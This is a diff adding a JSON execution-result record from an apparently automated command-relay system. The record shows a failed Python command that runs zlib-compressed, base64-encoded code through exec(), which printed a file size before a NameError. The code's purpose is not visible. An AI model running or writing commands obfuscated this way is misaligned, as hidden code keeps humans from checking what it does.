@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261129-df4-basejpg-001",
+  "replyTo": "task-20261129-df4-basejpg-001",
+  "cmd": "os.run",
+  "ok": false,
+  "at": "2026-12-03T07:55:17.544919+00:00",
+  "result": {
+    "ok": false,
+    "exit_code": 1,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNqFjr1OAzEQhHs/hSUK25JzV3BKESkVpIACilCBKPyzDgbOa9Y+Am+PnQI60ox2R/vNbJwzUuVlsZnQQSkaC7vgDudMbePWFOCmXVTkr/nAAxKvZFIJQOyPGmhJ8kmEMGc4CC1W310+mwARUl9ik6vNeBvTUlZ7k7zFr9GHaewVQ04n7GPTmct/T9sb4lm7F3Bv2wdaQDG7xQxJnmG0ICvUQGC8VCxTTFWK/c3jTuj3Rlul2LkYu55azLGlHClWkN1cT92G5NA3Qw0eTpP6rbi+v9sJxX4Acwh0vQ==')).decode())\nSIZE 348851\n",
+    "stderr": "Traceback (most recent call last):\n  File \"<string>\", line 1, in <module>\n    exec(__import__('zlib').decompress(__import__('base64').b64decode('eNqFjr1OAzEQhHs/hSUK25JzV3BKESkVpIACilCBKPyzDgbOa9Y+Am+PnQI60ox2R/vNbJwzUuVlsZnQQSkaC7vgDudMbePWFOCmXVTkr/nAAxKvZFIJQOyPGmhJ8kmEMGc4CC1W310+mwARUl9ik6vNeBvTUlZ7k7zFr9GHaewVQ04n7GPTmct/T9sb4lm7F3Bv2wdaQDG7xQxJnmG0ICvUQGC8VCxTTFWK/c3jTuj3Rlul2LkYu55azLGlHClWkN1cT92G5NA3Qw0eTpP6rbi+v9sJxX4Acwh0vQ==')).decode())\n    ~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^\n  File \"<string>\", line 6, in <module>\nNameError: name 'base64' is not defined. Did you forget to import 'base64'?\n",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-112517.log",
+    "duration_ms": 5251,
+    "success": false
+  }
+}
